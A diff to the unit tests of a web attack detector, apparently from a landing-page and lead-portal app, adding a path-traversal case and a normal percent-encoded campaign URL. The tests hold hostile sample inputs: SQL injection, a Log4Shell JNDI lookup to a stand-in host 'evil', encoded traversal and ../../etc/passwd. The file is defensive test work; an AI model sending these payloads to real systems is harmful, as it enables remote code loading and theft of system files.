@@ -19,7 +19,7 @@ describe('detectAttack', () => {
     expect(detectAttack('/landing', "?id=' or 1=1 --")?.kind).toBe('attack_payload');
     expect(detectAttack('/landing', '?x=${jndi:ldap://evil/a}')?.kind).toBe('attack_payload');
     expect(detectAttack('/landing', '?x=%2e%2e%2fsecret')?.kind).toBe('attack_payload');
-    expect(detectAttack('/landing', '?x=%E0%A4%A')?.kind).toBe('attack_payload');
+    expect(detectAttack('/landing', '?x=%E0%A4%A&y=../../etc/passwd')?.kind).toBe('attack_payload');
   });
 
   it('lets normal traffic through', () => {
@@ -27,6 +27,7 @@ describe('detectAttack', () => {
       ['/', ''],
       ['/landing', '?utm_source=facebook&utm_campaign=otoño&fbclid=IwAR0abc'],
       ['/portal/leads', '?open=3f2b8c1e-6a4d-4e0b-9a41-2c8f0b7d5e11'],
+      ['/', '?utm_campaign=50%+dto'],
       ['/api/public/contact', ''],
       ['/auth/callback', '?code=abc123&next=/portal'],
       ['/gracias', '?session_id=cs_live_a1B2c3'],
